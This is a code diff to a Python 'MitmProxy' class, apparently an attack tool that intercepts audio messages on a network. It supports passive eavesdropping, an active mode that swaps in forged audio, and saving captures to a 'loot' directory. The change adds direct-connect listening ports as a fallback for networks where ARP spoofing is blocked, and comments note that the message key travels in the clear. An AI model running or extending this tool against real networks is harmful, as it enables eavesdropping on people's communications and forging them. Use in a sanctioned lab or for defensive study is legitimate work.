@@ -89,6 +89,7 @@ class MitmProxy:
         transform=None,                 # callable(real_audio) -> substitute_audio
         loot_dir: str = "captures",
         listen_host: str = "0.0.0.0",
+        extra_ports=None,               # also accept DIRECT connections on these
     ):
         # passive = eavesdrop, still deliver the original to the receiver.
         # active  = replace the audio and deliver the forgery immediately.
@@ -97,6 +98,10 @@ class MitmProxy:
         assert mode in ("passive", "active", "hold")
         self.listen_host = listen_host
         self.listen_port = listen_port
+        # Extra ports let the proxy also receive DIRECT connections (no ARP /
+        # no iptables redirect): the sender just points at the attacker's IP on
+        # this port. Reliable on any WiFi where ARP spoofing is blocked.
+        self.extra_ports = list(extra_ports or [])
         self.target_host = target_host
         self.target_port = target_port
         self.mode = mode
@@ -105,40 +110,60 @@ class MitmProxy:
 
         self._intercepts: list[Intercept] = []
         self._lock = threading.Lock()
-        self._server_sock: socket.socket | None = None
-        self._thread: threading.Thread | None = None
+        self._server_socks: list[socket.socket] = []
+        self._threads: list[threading.Thread] = []
+        self._listen_ports: set[int] = set()   # all ports WE listen on
         self._running = False
 
         os.makedirs(self.loot_dir, exist_ok=True)
 
     # -- lifecycle ---------------------------------------------------------
+    def _bind(self, port: int) -> socket.socket:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        s.bind((self.listen_host, port))
+        s.listen(5)
+        return s
+
     def start(self) -> None:
-        self._server_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        self._server_sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-        self._server_sock.bind((self.listen_host, self.listen_port))
-        self.listen_port = self._server_sock.getsockname()[1]
-        self._server_sock.listen(5)
         self._running = True
-        self._thread = threading.Thread(target=self._accept_loop, daemon=True)
-        self._thread.start()
-        print(f"[proxy] listening on {self.listen_host}:{self.listen_port}, "
-              f"relaying to {self.target_host}:{self.target_port} "
-              f"[mode={self.mode}]")
+        # primary port (redirected traffic lands here)
+        primary = self._bind(self.listen_port)
+        self.listen_port = primary.getsockname()[1]
+        self._server_socks.append(primary)
+        # extra direct-connect ports (sender points straight at us)
+        for p in self.extra_ports:
+            if p and p != self.listen_port:
+                try:
+                    self._server_socks.append(self._bind(p))
+                except OSError as exc:
+                    print(f"[proxy] could not bind extra port {p}: {exc}")
+        self._listen_ports = {s.getsockname()[1] for s in self._server_socks}
+        for s in self._server_socks:
+            t = threading.Thread(target=self._accept_loop, args=(s,), daemon=True)
+            t.start()
+            self._threads.append(t)
+        ports = ", ".join(str(s.getsockname()[1]) for s in self._server_socks)
+        print(f"[proxy] listening on {self.listen_host}:[{ports}], "
+              f"relaying to {self.target_host}:{self.target_port} [mode={self.mode}]")
 
     def stop(self) -> None:
         self._running = False
-        if self._server_sock:
-            self._server_sock.close()
+        for s in self._server_socks:
+            try:
+                s.close()
+            except Exception:
+                pass
 
     def get_intercepts(self) -> list[Intercept]:
         with self._lock:
             return list(self._intercepts)
 
     # -- relay logic -------------------------------------------------------
-    def _accept_loop(self) -> None:
+    def _accept_loop(self, server_sock) -> None:
         while self._running:
             try:
-                conn, addr = self._server_sock.accept()
+                conn, addr = server_sock.accept()
             except OSError:
                 break
             try:
@@ -156,7 +181,9 @@ class MitmProxy:
         # target when it is unavailable (e.g. a direct, non-redirected connect).
         rhost, rport = self.target_host, self.target_port
         odst = _original_dst(conn)
-        if odst and odst[1] != self.listen_port:
+        # Use the recovered destination ONLY if it isn't one of our own listening
+        # ports — otherwise a direct connection would make us relay to ourselves.
+        if odst and odst[1] not in self._listen_ports:
             rhost, rport = odst
 
         # (1) read the message; the key is in the clear in the header
